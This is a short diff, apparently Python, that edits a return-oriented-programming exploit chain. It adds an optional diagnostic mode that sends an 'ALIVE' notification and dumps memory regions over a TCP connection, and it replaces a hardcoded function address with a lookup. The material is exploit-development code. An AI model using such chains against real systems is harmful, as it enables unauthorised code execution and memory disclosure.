+    if diag:
+        r.notif_tcp_later(b'B:ALIVE!')
 
     r.nop()
     m0 = r.pos() + 8
-    r.pop_rdi(0); r.call_n(rop.N_SENDNOTIF)
+    r.pop_rdi(0); r.call_n(sn['sendnotif'])
 
     buf_slot = r.tcp_send(8)
+
+    if diag:
+        for name, addr, size in bootstrap_dump_regions(N, fw=fw, buf_data_off=buf_off):
+            r.tcp_send_addr(addr, size)
 
     r.reload_loop(CHAIN_B, size=RELOAD_SIZE, conn_fd_loc=CONN_FD_LOC)
 
